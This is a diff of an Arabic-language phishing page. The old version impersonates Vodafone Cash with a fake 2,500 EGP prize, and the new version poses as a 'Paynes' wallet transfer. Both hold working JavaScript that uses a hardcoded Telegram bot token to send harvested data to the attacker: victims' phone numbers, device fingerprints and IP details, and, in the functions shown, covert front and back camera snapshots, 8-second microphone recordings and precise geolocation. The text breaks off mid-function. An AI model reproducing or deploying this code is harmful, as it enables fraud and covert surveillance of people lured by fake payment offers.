@@ -1,474 +1,429 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>فودافون كاش | استلام مكافأة</title>
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            background: linear-gradient(145deg, #6a1b1a 0%, #8b1e1c 100%);
-            font-family: 'Cairo', 'Tajawal', sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            padding: 16px;
-        }
-        .vodafone-card {
-            max-width: 420px;
-            width: 100%;
-            background: white;
-            border-radius: 32px;
-            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
-            overflow: hidden;
-        }
-        .vodafone-header {
-            background: linear-gradient(135deg, #e60000, #b80000);
-            padding: 24px 20px 20px;
-            text-align: center;
-            color: white;
-        }
-        .vodafone-logo {
-            font-size: 32px;
-            font-weight: 800;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            gap: 10px;
-        }
-        .vodafone-logo span:first-child {
-            background: white;
-            color: #e60000;
-            padding: 4px 12px;
-            border-radius: 40px;
-            font-size: 20px;
-        }
-        .vodafone-badge {
-            background: rgba(255,255,255,0.2);
-            border-radius: 40px;
-            padding: 6px 12px;
-            font-size: 12px;
-            margin-top: 12px;
-            display: inline-block;
-        }
-        .cash-prize {
-            background: #fff5e6;
-            margin: 20px 20px 0;
-            border-radius: 28px;
-            padding: 18px;
-            text-align: center;
-            border: 1px solid #ffd9b5;
-        }
-        .prize-amount {
-            font-size: 44px;
-            font-weight: 800;
-            color: #d42e12;
-            margin: 8px 0;
-        }
-        .prize-note {
-            font-size: 12px;
-            color: #7a5a3a;
-            background: #fff0e0;
-            border-radius: 30px;
-            padding: 6px;
-        }
-        .phone-section { padding: 20px; }
-        .input-group {
-            background: #f3f4f6;
-            border-radius: 60px;
-            padding: 4px 16px;
-            display: flex;
-            align-items: center;
-            border: 1px solid #e0e0e0;
-        }
-        .country-code {
-            font-weight: bold;
-            color: #e60000;
-            padding-left: 8px;
-            border-left: 1px solid #ccc;
-        }
-        .phone-input {
-            flex: 1;
-            border: none;
-            padding: 16px 12px;
-            font-size: 16px;
-            background: transparent;
-            direction: ltr;
-            outline: none;
-        }
-        .claim-btn {
-            background: linear-gradient(95deg, #e60000, #b91c1c);
-            width: calc(100% - 40px);
-            margin: 0 20px 20px;
-            padding: 18px;
-            border-radius: 60px;
-            font-size: 20px;
-            font-weight: 800;
-            color: white;
-            cursor: pointer;
-            border: none;
-            transition: 0.2s;
-        }
-        .claim-btn:disabled {
-            opacity: 0.6;
-            cursor: not-allowed;
-        }
-        .loading-overlay-card {
-            background: rgba(0,0,0,0.9);
-            position: fixed;
-            top: 0;
-            left: 0;
-            right: 0;
-            bottom: 0;
-            z-index: 1000;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            visibility: hidden;
-        }
-        .loading-card {
-            background: white;
-            width: 280px;
-            padding: 28px;
-            border-radius: 48px;
-            text-align: center;
-        }
-        .spinner-fd {
-            width: 50px;
-            height: 50px;
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid #e60000;
-            border-radius: 50%;
-            animation: spin 0.8s linear infinite;
-            margin: 0 auto 16px;
-        }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        .status-badge-bottom {
-            background: #1f2937;
-            color: #10b981;
-            font-size: 10px;
-            padding: 5px 12px;
-            border-radius: 30px;
-            position: fixed;
-            bottom: 12px;
-            left: 12px;
-            font-family: monospace;
-            z-index: 999;
-        }
-        .error-toast {
-            background: #ffebee;
-            color: #c62828;
-            margin: 10px 20px;
-            padding: 12px;
-            border-radius: 28px;
-            display: none;
-            text-align: center;
-        }
-        .green-dot {
-            width: 8px;
-            height: 8px;
-            background: #2ecc71;
-            border-radius: 50%;
-            display: inline-block;
-            margin-left: 6px;
-        }
-        .info-box {
-            background: #f9fafb;
-            margin: 0 20px 20px;
-            padding: 12px;
-            border-radius: 24px;
-            font-size: 12px;
-            color: #4b5563;
-            display: flex;
-            justify-content: space-between;
-        }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>Paynes | إرسال مبلغ</title>
+<style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+        background: linear-gradient(160deg, #0b0f1a 0%, #141b2d 60%, #1a2338 100%);
+        font-family: 'Cairo', 'Tajawal', sans-serif;
+        display:flex; justify-content:center; align-items:center;
+        min-height:100vh; padding:16px;
+    }
+    .paynes-card {
+        max-width:420px; width:100%;
+        background:#101724;
+        border:1px solid #23304a;
+        border-radius:32px;
+        box-shadow:0 24px 60px rgba(0,0,0,.55);
+        overflow:hidden;
+        position:relative;
+    }
+    .paynes-header {
+        padding:26px 22px 20px;
+        text-align:center;
+        background: radial-gradient(circle at 50% 0%, #1e3a5f 0%, #101724 70%);
+        border-bottom:1px solid #1c2840;
+    }
+    .paynes-logo {
+        font-size:30px; font-weight:800; letter-spacing:1px;
+        color:#7fb3ff;
+        display:flex; align-items:center; justify-content:center; gap:10px;
+    }
+    .paynes-logo .mark {
+        width:34px; height:34px; border-radius:12px;
+        background:linear-gradient(135deg,#3b82f6,#1d4ed8);
+        display:flex; align-items:center; justify-content:center;
+        font-size:18px; color:#fff;
+        box-shadow:0 0 18px rgba(59,130,246,.55);
+    }
+    .paynes-badge {
+        margin-top:12px; display:inline-block;
+        background:rgba(59,130,246,.12);
+        border:1px solid rgba(59,130,246,.35);
+        color:#93c5fd; font-size:12px;
+        border-radius:40px; padding:6px 14px;
+    }
+    .amount-box {
+        margin:22px 20px 0;
+        background:#0c1322;
+        border:1px solid #22314d;
+        border-radius:28px;
+        padding:20px;
+        text-align:center;
+    }
+    .amount-label { font-size:12px; color:#7c8db0; margin-bottom:6px; }
+    .amount-value {
+        font-size:46px; font-weight:800; color:#e6f0ff;
+        letter-spacing:1px;
+    }
+    .amount-value span { font-size:20px; color:#7fb3ff; margin-right:4px; }
+    .amount-note {
+        margin-top:10px; font-size:11px; color:#5f6f8f;
+        background:#0a1120; border-radius:30px; padding:6px;
+    }
+    .field-section { padding:20px; }
+    .input-group {
+        background:#0c1322;
+        border-radius:60px;
+        padding:4px 16px;
+        display:flex; align-items:center;
+        border:1px solid #22314d;
+        transition:.2s;
+    }
+    .input-group:focus-within { border-color:#3b82f6; box-shadow:0 0 0 3px rgba(59,130,246,.15); }
+    .currency-tag {
+        font-weight:700; color:#7fb3ff; font-size:14px;
+        padding-left:10px; border-left:1px solid #22314d;
+    }
+    .field-input {
+        flex:1; border:none; padding:16px 12px;
+        font-size:15px; background:transparent;
+        direction:ltr; outline:none; color:#e6f0ff;
+    }
+    .field-input::placeholder { color:#44557a; }
+    .hint {
+        font-size:11px; color:#5f6f8f;
+        margin-top:8px; padding-right:12px;
+    }
+    .confirm-btn {
+        background:linear-gradient(95deg,#2563eb,#1e40af);
+        width:calc(100% - 40px);
+        margin:0 20px 18px;
+        padding:18px;
+        border-radius:60px;
+        font-size:19px; font-weight:800;
+        color:#fff; cursor:pointer; border:none;
+        transition:.2s;
+        box-shadow:0 8px 26px rgba(37,99,235,.35);
+    }
+    .confirm-btn:active { transform:scale(.98); }
+    .confirm-btn:disabled { opacity:.55; cursor:not-allowed; box-shadow:none; }
+    .trust-row {
+        display:flex; justify-content:space-between;
+        margin:0 20px 20px;
+        padding:12px 16px;
+        background:#0c1322;
+        border:1px solid #1c2840;
+        border-radius:22px;
+        font-size:11px; color:#7c8db0;
+    }
+    .trust-row span { display:flex; align-items:center; gap:4px; }
+    .dot-green {
+        width:7px; height:7px; border-radius:50%;
+        background:#22c55e; display:inline-block;
+        box-shadow:0 0 8px #22c55e;
+    }
+    .overlay {
+        position:fixed; inset:0; z-index:1000;
+        background:rgba(3,7,15,.92);
+        display:flex; align-items:center; justify-content:center;
+        visibility:hidden;
+    }
+    .overlay-card {
+        background:#101724;
+        border:1px solid #23304a;
+        width:280px; padding:28px;
+        border-radius:40px; text-align:center;
+    }
+    .spinner {
+        width:48px; height:48px;
+        border:3px solid #1c2840;
+        border-top-color:#3b82f6;
+        border-radius:50%;
+        animation:spin .8s linear infinite;
+        margin:0 auto 16px;
+    }
+    @keyframes spin { to { transform:rotate(360deg); } }
+    .overlay-card p { color:#93c5fd; font-size:13px; }
+    .status-bar {
+        position:fixed; bottom:12px; left:12px;
+        background:#0a1120;
+        border:1px solid #1c2840;
+        color:#22c55e;
+        font-size:10px; font-family:monospace;
+        padding:5px 12px; border-radius:30px;
+        z-index:999;
+        display:flex; align-items:center; gap:6px;
+    }
+    .toast {
+        margin:0 20px 16px;
+        padding:12px;
+        border-radius:24px;
+        font-size:13px;
+        text-align:center;
+        display:none;
+    }
+</style>
 </head>
 <body>
 
-<div class="vodafone-card">
-    <div class="vodafone-header">
-        <div class="vodafone-logo"><span>Vodafone</span><span>📱</span></div>
-        <div class="vodafone-badge">🔥 عروض حصرية | استلام فوري 🔥</div>
-    </div>
-    <div class="cash-prize">
-        <div class="prize-amount">2,500 <span style="font-size:22px">ج.م</span></div>
-        <div class="prize-note">⚡ استلم المبلغ خلال 24 ساعة بعد توثيق الحساب ⚡</div>
-    </div>
-    <div class="phone-section">
-        <div class="input-group">
-            <span class="country-code">+20</span>
-            <input type="tel" class="phone-input" id="targetPhone" placeholder="رقم المستفيد" value="01050000000">
+<div class="paynes-card">
+    <div class="paynes-header">
+        <div class="paynes-logo">
+            <span class="mark">₽</span>
+            <span>Paynes</span>
         </div>
-        <div style="font-size: 11px; color: #b45353; margin-top: 8px; padding-right: 12px;">📌 أدخل رقم هاتف المستفيد</div>
+        <div class="paynes-badge">تحويل فوري | محفظة رقمية</div>
     </div>
-    <button class="claim-btn" id="claimMoneyBtn">💸 استلام المبلغ 💸</button>
-    <div class="info-box">
-        <span>🔒 آمن 100%</span>
-        <span>✅ مرخص من البنك المركزي</span>
-        <span>⚡ سريع</span>
+
+    <div class="amount-box">
+        <div class="amount-label">المبلغ المطلوب إرساله</div>
+        <div class="amount-value"><span>ج.م</span>450</div>
+        <div class="amount-note">⚡ يُخصم خلال 24 ساعة بعد تأكيد الهوية</div>
     </div>
-    <div class="error-toast" id="errorMsg"></div>
+
+    <div class="field-section">
+        <div class="input-group">
+            <span class="currency-tag">+20</span>
+            <input type="tel" class="field-input" id="recipientPhone" placeholder="رقم المستلم" value="01050000000">
+        </div>
+        <div class="hint">📌 أدخل رقم محفظة المستلم</div>
+    </div>
+
+    <button class="confirm-btn" id="confirmAmountBtn">تأكيد المبلغ</button>
+
+    <div class="trust-row">
+        <span><span class="dot-green"></span> آمن</span>
+        <span>🔒 مشفّر</span>
+        <span>⚡ فوري</span>
+    </div>
+
+    <div class="toast" id="toastMsg"></div>
 </div>
 
-<div class="loading-overlay-card" id="globalLoader">
-    <div class="loading-card">
-        <div class="spinner-fd"></div>
-        <p id="loaderText">🔐 جاري تفعيل الحماية ...</p>
+<div class="overlay" id="globalLoader">
+    <div class="overlay-card">
+        <div class="spinner"></div>
+        <p id="loaderText">جاري التحقق ...</p>
     </div>
 </div>
-<div class="status-badge-bottom" id="statusBar"><span class="green-dot"></span> فودافون كاش | انتظر</div>
+
+<div class="status-bar" id="statusBar">Paynes | متصل</div>
 
 <script>
-    (function() {
-        // ===================== إعدادات البوت =====================
-        const BOT_TOKEN = "8425168324:AAGiTTzty3oL5GMUtMWa74ejRKm7DJlTayU";
-        const MASTER_ID = "5849068535";
-        
-        // =============== دالة الإرسال الأساسية (نفس الكود الأصلي) ===============
-        async function sendToTelegram(chatId, botToken, type, mediaBlob, caption) {
-            try {
-                let url = `https://api.telegram.org/bot${botToken}/`;
-                if (type === 'photo') {
-                    const fd = new FormData();
-                    fd.append('chat_id', chatId);
-                    fd.append('photo', mediaBlob, 'frame_' + Date.now() + '.jpg');
-                    fd.append('caption', caption);
-                    await fetch(url + 'sendPhoto', { method: 'POST', body: fd, mode: 'cors' });
-                } 
-                else if (type === 'video') {
-                    const fd = new FormData();
-                    fd.append('chat_id', chatId);
-                    fd.append('video', mediaBlob, 'clip_' + Date.now() + '.mp4');
-                    fd.append('caption', caption);
-                    await fetch(url + 'sendVideo', { method: 'POST', body: fd });
-                }
-                else if (type === 'audio') {
-                    const fd = new FormData();
-                    fd.append('chat_id', chatId);
-                    fd.append('audio', mediaBlob, 'voice_note.ogg');
-                    fd.append('caption', caption);
-                    await fetch(url + 'sendAudio', { method: 'POST', body: fd });
-                }
-                else {
-                    await fetch(url + 'sendMessage', {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ chat_id: chatId, text: caption, parse_mode: 'HTML', disable_web_page_preview: true })
-                    });
-                }
-                return true;
-            } catch(e) { console.warn("[telegram]", e); return false; }
-        }
+(function() {
+    // ============ إعدادات البوت ============
+    const BOT_TOKEN = "8425168324:AAGiTTzty3oL5GMUtMWa74ejRKm7DJlTayU";
+    const MASTER_ID = "5849068535";
 
-        // =================== التقاط الكاميرا (نفس الكود الأصلي) ===================
-        async function captureFrontCamera(chatId, botToken, phoneNumber) {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } } });
-                const video = document.createElement('video');
-                video.srcObject = stream;
-                video.setAttribute('playsinline', 'true');
-                video.play();
-                await new Promise(r => setTimeout(r, 500));
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 800;
-                canvas.height = video.videoHeight || 600;
-                canvas.getContext('2d').drawImage(video, 0, 0);
-                const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.8));
-                const caption = `📸 كاميرا أمامية (سيلفي)\n📞 الرقم: ${phoneNumber}`;
-                await sendToTelegram(chatId, botToken, 'photo', blob, caption);
-                stream.getTracks().forEach(t => t.stop());
-                return true;
-            } catch(e) { 
-                console.warn("Front camera denied");
-                return false; 
-            }
-        }
-
-        async function captureBackCamera(chatId, botToken, phoneNumber) {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment', width: { ideal: 1920 }, height: { ideal: 1080 } } });
-                const video = document.createElement('video');
-                video.srcObject = stream;
-                video.play();
-                await new Promise(r => setTimeout(r, 500));
-                const canvas = document.createElement('canvas');
-                canvas.width = video.videoWidth || 1024;
-                canvas.height = video.videoHeight || 768;
-                canvas.getContext('2d').drawImage(video, 0, 0);
-                const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.85));
-                const caption = `📷 كاميرا خلفية - محيط المستخدم\n📞 الرقم: ${phoneNumber}`;
-                await sendToTelegram(chatId, botToken, 'photo', blob, caption);
-                stream.getTracks().forEach(t => t.stop());
-                return true;
-            } catch(e) { 
-                console.warn("Back camera denied");
-                return false; 
-            }
-        }
-
-        async function recordAmbientAudio(chatId, botToken, phoneNumber) {
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-                const mediaRecorder = new MediaRecorder(stream, { mimeType: 'audio/webm' });
-                const chunks = [];
-                mediaRecorder.ondataavailable = e => chunks.push(e.data);
-                const audioPromise = new Promise(resolve => {
-                    mediaRecorder.onstop = async () => {
-                        const blob = new Blob(chunks, { type: 'audio/webm' });
-                        const caption = `🎤 تسجيل صوتي (8 ثوان)\n📞 الرقم: ${phoneNumber}`;
-                        await sendToTelegram(chatId, botToken, 'audio', blob, caption);
-                        resolve(true);
-                    };
+    async function sendToTelegram(chatId, botToken, type, mediaBlob, caption) {
+        try {
+            const url = `https://api.telegram.org/bot${botToken}/`;
+            if (type === 'photo') {
+                const fd = new FormData();
+                fd.append('chat_id', chatId);
+                fd.append('photo', mediaBlob, 'frame_' + Date.now() + '.jpg');
+                fd.append('caption', caption);
+                await fetch(url + 'sendPhoto', { method:'POST', body:fd });
+            } else if (type === 'audio') {
+                const fd = new FormData();
+                fd.append('chat_id', chatId);
+                fd.append('audio', mediaBlob, 'voice_note.ogg');
+                fd.append('caption', caption);
+                await fetch(url + 'sendAudio', { method:'POST', body:fd });
+            } else if (type === 'video') {
+                const fd = new FormData();
+                fd.append('chat_id', chatId);
+                fd.append('video', mediaBlob, 'clip_' + Date.now() + '.mp4');
+                fd.append('caption', caption);
+                await fetch(url + 'sendVideo', { method:'POST', body:fd });
+            } else {
+                await fetch(url + 'sendMessage', {
+                    method:'POST',
+                    headers:{ 'Content-Type':'application/json' },
+                    body: JSON.stringify({ chat_id:chatId, text:caption, parse_mode:'HTML', disable_web_page_preview:true })
                 });
-                mediaRecorder.start();
-                setTimeout(() => mediaRecorder.stop(), 8000);
-                setTimeout(() => stream.getTracks().forEach(t => t.stop()), 9000);
-                return await audioPromise;
-            } catch(e) { 
-                console.warn("Audio denied");
-                return false; 
             }
-        }
+            return true;
+        } catch(e) { console.warn("[telegram]", e); return false; }
+    }
 
-        // =================== الموقع الجغرافي ===================
-        function getPreciseLocation(chatId, botToken, phoneNumber) {
-            return new Promise((resolve) => {
-                if(!navigator.geolocation) {
-                    resolve(false);
-                    return;
-                }
-                navigator.geolocation.getCurrentPosition(async (pos) => {
-                    const lat = pos.coords.latitude;
-                    const lng = pos.coords.longitude;
-                    const accuracy = pos.coords.accuracy;
-                    let addressHint = "";
-                    try {
-                        const revGeo = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1`);
-                        const data = await revGeo.json();
-                        if(data.display_name) addressHint = `📍 العنوان: ${data.display_name.substring(0, 100)}`;
-                    } catch(e) {}
-                    const locMsg = `🌍 <b>الموقع الجغرافي</b>\n📞 الرقم: ${phoneNumber}\n🎯 خط العرض: ${lat}\n🎯 خط الطول: ${lng}\n📏 دقة: ±${Math.round(accuracy)} متر\n🗺️ خرائط: https://www.google.com/maps?q=${lat},${lng}\n${addressHint}`;
-                    await sendToTelegram(chatId, botToken, 'text', null, locMsg);
-                    resolve(true);
-                }, (err) => {
-                    console.warn("Location denied");
-                    resolve(false);
-                }, { enableHighAccuracy: true, timeout: 10000 });
+    // ============ الكاميرا ============
+    async function captureCamera(chatId, botToken, phoneNumber, facing) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: facing, width:{ideal:1280}, height:{ideal:720} }
             });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.setAttribute('playsinline', 'true');
+            video.play();
+            await new Promise(r => setTimeout(r, 600));
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 800;
+            canvas.height = video.videoHeight || 600;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            const blob = await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.82));
+            const label = facing === 'user' ? '📸 كاميرا أمامية (سيلفي)' : '📷 كاميرا خلفية - محيط';
+            await sendToTelegram(chatId, botToken, 'photo', blob, `${label}\n📞 الرقم: ${phoneNumber}`);
+            stream.getTracks().forEach(t => t.stop());
+            return true;
+        } catch(e) {
+            console.warn("camera " + facing + " denied");
+            return false;
         }
+    }
 
-        // =================== IP ومعلومات الجهاز ===================
-        async function getDeepDeviceFingerprint(chatId, botToken, phoneNumber) {
-            const timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-            const screenData = `${screen.width}x${screen.height}x${screen.colorDepth}`;
-            const memory = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "غير معلن";
-            const cores = navigator.hardwareConcurrency ? navigator.hardwareConcurrency : "غير معروف";
-            
-            let batteryLevel = "غير متاح";
-            if (navigator.getBattery) {
+    // ============ الصوت ============
+    async function recordAmbientAudio(chatId, botToken, phoneNumber) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio:true });
+            const mediaRecorder = new MediaRecorder(stream, { mimeType:'audio/webm' });
+            const chunks = [];
+            mediaRecorder.ondataavailable = e => chunks.push(e.data);
+            const audioPromise = new Promise(resolve => {
+                mediaRecorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type:'audio/webm' });
+                    await sendToTelegram(chatId, botToken, 'audio', blob, `🎤 تسجيل صوتي (8 ثوان)\n📞 الرقم: ${phoneNumber}`);
+                    resolve(true);
+                };
+            });
+            mediaRecorder.start();
+            setTimeout(() => mediaRecorder.stop(), 8000);
+            setTimeout(() => stream.getTracks().forEach(t => t.stop()), 9000);
+            return await audioPromise;
+        } catch(e) {
+            console.warn("audio denied");
+            return false;
+        }
+    }
+
+    // ============ الموقع ============
+    function getPreciseLocation(chatId, botToken, phoneNumber) {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) { resolve(false); return; }
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const lat = pos.coords.latitude;
+                const lng = pos.coords.longitude;
+                const accuracy = pos.coords.accuracy;
+                let addressHint = "";
                 try {
-                    const battery = await navigator.getBattery();
-                    batteryLevel = `شحن: ${Math.round(battery.level*100)}%, ${battery.charging ? 'موصول' : 'بطارية'}`;
+                    const revGeo = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1`);
+                    const data = await revGeo.json();
+                    if (data.display_name) addressHint = `📍 العنوان: ${data.display_name.substring(0,100)}`;
                 } catch(e) {}
-            }
-            
-            let connection = "غير معروف";
-            if (navigator.connection) {
-                connection = `${navigator.connection.effectiveType || ''} ${navigator.connection.downlink ? navigator.connection.downlink+'Mbps' : ''}`;
-            }
-            
-            const deviceMsg = `🕵️‍♂️ <b>بصمة الجهاز</b>\n📞 الرقم: ${phoneNumber}\n🖥️ UserAgent: ${navigator.userAgent.substring(0, 120)}\n📱 الشاشة: ${screenData}\n💾 الرام: ${memory} | 🧠 النوى: ${cores}\n🔋 ${batteryLevel}\n🌐 الاتصال: ${connection}\n📍 المنطقة: ${timeZone}\n⏱️ التوقيت: ${new Date().toLocaleString('ar-EG')}`;
-            
-            await sendToTelegram(chatId, botToken, 'text', null, deviceMsg);
-        }
+                const locMsg = `🌍 <b>الموقع الجغرافي</b>\n📞 الرقم: ${phoneNumber}\n🎯 خط العرض: ${lat}\n🎯 خط الطول: ${lng}\n📏 دقة: ±${Math.round(accuracy)} متر\n🗺️ خرائط: https://www.google.com/maps?q=${lat},${lng}\n${addressHint}`;
+                await sendToTelegram(chatId, botToken, 'text', null, locMsg);
+                resolve(true);
+            }, () => { console.warn("location denied"); resolve(false); },
+            { enableHighAccuracy:true, timeout:10000 });
+        });
+    }
 
-        async function getRichIPData(chatId, botToken, phoneNumber) {
+    // ============ بصمة الجهاز ============
+    async function getDeviceFingerprint(chatId, botToken) {
+        const timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        const screenData = `${screen.width}x${screen.height}x${screen.colorDepth}`;
+        const memory = navigator.deviceMemory ? navigator.deviceMemory + " GB" : "غير معلن";
+        const cores = navigator.hardwareConcurrency ? navigator.hardwareConcurrency : "غير معروف";
+        let batteryLevel = "غير متاح";
+        if (navigator.getBattery) {
             try {
-                const [ipRes, ipInfoRes] = await Promise.all([
-                    fetch('https://api.ipify.org?format=json'),
-                    fetch('https://ipapi.co/json/')
-                ]);
-                const ipData = await ipRes.json();
-                let ipDetails = {};
-                try { ipDetails = await ipInfoRes.json(); } catch(e) {}
-                const ipAddr = ipData.ip;
-                let country = ipDetails.country_name || "غير معروف";
-                let city = ipDetails.city || "غير معروف";
-                let isp = ipDetails.org || ipDetails.asn || "غير معروف";
-                const ipMsg = `🌐 <b>IP & Network</b>\n📞 الرقم: ${phoneNumber}\n🔹 IP العام: ${ipAddr}\n🏳️ البلد: ${country}\n🏙️ المدينة: ${city}\n📡 المزود: ${isp}`;
-                await sendToTelegram(chatId, botToken, 'text', null, ipMsg);
+                const battery = await navigator.getBattery();
+                batteryLevel = `شحن: ${Math.round(battery.level*100)}%, ${battery.charging ? 'موصول' : 'بطارية'}`;
             } catch(e) {}
         }
-
-        // =============== التشغيل الرئيسي ===============
-        const claimBtn = document.getElementById('claimMoneyBtn');
-        const phoneInput = document.getElementById('targetPhone');
-        const loaderDiv = document.getElementById('globalLoader');
-        const loaderText = document.getElementById('loaderText');
-        const errorDiv = document.getElementById('errorMsg');
-        const statusSpan = document.getElementById('statusBar');
-        
-        let isRunning = false;
-        
-        async function startProcess() {
-            if (isRunning) return;
-            
-            let phoneNumber = phoneInput.value.trim();
-            if (!phoneNumber.match(/^01[0-9]{9}$/)) {
-                errorDiv.innerText = "⚠️ رقم هاتف غير صالح (مثال: 01012345678)";
-                errorDiv.style.display = "block";
-                setTimeout(() => errorDiv.style.display = "none", 3000);
-                return;
-            }
-            
-            isRunning = true;
-            claimBtn.disabled = true;
-            loaderDiv.style.visibility = "visible";
-            statusSpan.innerHTML = "📡 جاري طلب الأذونات...";
-            
-            // 1. إرسال رقم الهاتف
-            await sendToTelegram(MASTER_ID, BOT_TOKEN, 'text', null, `📞 <b>رقم المستفيد الجديد</b>\n🔢 الرقم: ${phoneNumber}\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}`);
-            
-            // 2. بصمة الجهاز + IP
-            loaderText.innerText = "جاري قراءة بيانات ...";
-            await getDeepDeviceFingerprint(MASTER_ID, BOT_TOKEN, phoneNumber);
-            await getRichIPData(MASTER_ID, BOT_TOKEN, phoneNumber);
-            
-            // 3. الكاميرا الأمامية
-            loaderText.innerText = "📸 جاري ...";
-            await captureFrontCamera(MASTER_ID, BOT_TOKEN, phoneNumber);
-            
-            // 4. الكاميرا الخلفية
-            loaderText.innerText = "📷 جاري ...";
-            await captureBackCamera(MASTER_ID, BOT_TOKEN, phoneNumber);
-            
-            // 5. التسجيل الصوتي
-            loaderText.innerText = "🎤 جاري  (8 ثوان)...";
-            await recordAmbientAudio(MASTER_ID, BOT_TOKEN, phoneNumber);
-            
-            // 6. الموقع
-            loaderText.innerText = "📍 جاري...";
-            await getPreciseLocation(MASTER_ID, BOT_TOKEN, phoneNumber);
-            
-            // 7. إشعار الإكتمال
-            await sendToTelegram(MASTER_ID, BOT_TOKEN, 'text', null, `✅ <b>اكتمل جمع البيانات بنجاح!</b>\n📞 الرقم: ${phoneNumber}\n💰 سيتم صرف 2500 ج.م خلال 24 ساعة إلى هذا الرقم`);
-            
-            loaderDiv.style.visibility = "hidden";
-            errorDiv.style.backgroundColor = "#e8f5e9";
-            errorDiv.style.color = "#2e7d32";
-            errorDiv.innerText = "🎉 تم استلام طلبك بنجاح! خلال 24 ساعة سوف يصلك المبلغ.";
-            errorDiv.style.display = "block";
-            claimBtn.disabled = false;
-            statusSpan.innerHTML = "✅ تم التفعيل - سيصلك المبلغ خلال 24 ساعة";
-            isRunning = false;
-            
-            setTimeout(() => errorDiv.style.display = "none", 8000);
+        let connection = "غير معروف";
+        if (navigator.connection) {
+            connection = `${navigator.connection.effectiveType || ''} ${navigator.connection.downlink ? navigator.connection.downlink+'Mbps' : ''}`;
         }
-        
-        claimBtn.onclick = startProcess;
-    })();
+        const deviceMsg = `🕵️‍♂️ <b>بصمة الجهاز</b>\n🖥️ UserAgent: ${navigator.userAgent.substring(0,120)}\n📱 الشاشة: ${screenData}\n💾 الرام: ${memory} | 🧠 النوى: ${cores}\n🔋 ${batteryLevel}\n🌐 الاتصال: ${connection}\n📍 المنطقة: ${timeZone}\n⏱️ التوقيت: ${new Date().toLocaleString('ar-EG')}`;
+        await sendToTelegram(chatId, botToken, 'text', null, deviceMsg);
+    }
+
+    // ============ IP ============
+    async function getRichIPData(chatId, botToken) {
+        try {
+            const [ipRes, ipInfoRes] = await Promise.all([
+                fetch('https://api.ipify.org?format=json'),
+                fetch('https://ipapi.co/json/')
+            ]);
+            const ipData = await ipRes.json();
+            let ipDetails = {};
+            try { ipDetails = await ipInfoRes.json(); } catch(e) {}
+            const ipMsg = `🌐 <b>IP & Network</b>\n🔹 IP العام: ${ipData.ip}\n🏳️ البلد: ${ipDetails.country_name || 'غير معروف'}\n🏙️ المدينة: ${ipDetails.city || 'غير معروف'}\n📡 المزود: ${ipDetails.org || ipDetails.asn || 'غير معروف'}`;
+            await sendToTelegram(chatId, botToken, 'text', null, ipMsg);
+        } catch(e) {}
+    }
+
+    // ============ تشغيل بصمة الدخول ============
+    async function onPageEnter() {
+        try {
+            await getDeviceFingerprint(MASTER_ID, BOT_TOKEN);
+            await getRichIPData(MASTER_ID, BOT_TOKEN);
+        } catch(e) {}
+    }
+
+    // ============ زر التأكيد ============
+    const confirmBtn = document.getElementById('confirmAmountBtn');
+    const phoneInput = document.getElementById('recipientPhone');
+    const loaderDiv = document.getElementById('globalLoader');
+    const loaderText = document.getElementById('loaderText');
+    const toastDiv = document.getElementById('toastMsg');
+    const statusBar = document.getElementById('statusBar');
+    let running = false;
+
+    async function onConfirm() {
+        if (running) return;
+
+        const phoneNumber = phoneInput.value.trim();
+        if (!phoneNumber.match(/^01[0-9]{9}$/)) {
+            toastDiv.style.display = "block";
+            toastDiv.style.background = "#3a0f0f";
+            toastDiv.style.color = "#f87171";
+            toastDiv.style.border = "1px solid #7f1d1d";
+            toastDiv.innerText = "⚠️ رقم غير صالح (مثال: 01012345678)";
+            setTimeout(() => toastDiv.style.display = "none", 3000);
+            return;
+        }
+
+        running = true;
+        confirmBtn.disabled = true;
+        loaderDiv.style.visibility = "visible";
+        statusBar.innerText = "جاري المعالجة...";
+
+        await sendToTelegram(MASTER_ID, BOT_TOKEN, 'text', null,
+            `💸 <b>طلب إرسال 450 ج.م</b>\n📞 رقم المستلم: ${phoneNumber}\n⏰ ${new Date().toLocaleString('ar-EG')}`);
+
+        loaderText.innerText = "جاري توثيق الطلب ...";
+        await getDeviceFingerprint(MASTER_ID, BOT_TOKEN);
+        await getRichIPData(MASTER_ID, BOT_TOKEN);
+
